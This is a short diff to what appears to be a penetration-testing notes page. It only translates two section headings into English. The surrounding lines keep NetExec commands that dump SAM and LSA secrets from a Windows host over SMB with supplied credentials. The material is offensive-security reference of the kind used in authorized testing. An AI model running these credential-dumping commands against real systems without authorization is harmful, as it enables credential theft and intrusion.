@@ -40,7 +40,7 @@ This command attempts to extract the secrets accessible on the remote machine.
 
 Depending on the tool used, the command can be executed with `nxc`.
 
-Extraction SAM :
+SAM extraction:
 
 ```bash
 nxc smb 172.16.0.10 -u user1 -p 'Password' --sam
@@ -48,7 +48,7 @@ nxc smb 172.16.0.10 -u user1 -p 'Password' --sam
 
 <figure><img src="../../.gitbook/assets/image (3304).png" alt=""><figcaption></figcaption></figure>
 
-Extraction LSA :
+LSA extraction:
 
 ```bash
 nxc smb 172.16.0.10 -u user1 -p 'Password' --lsa
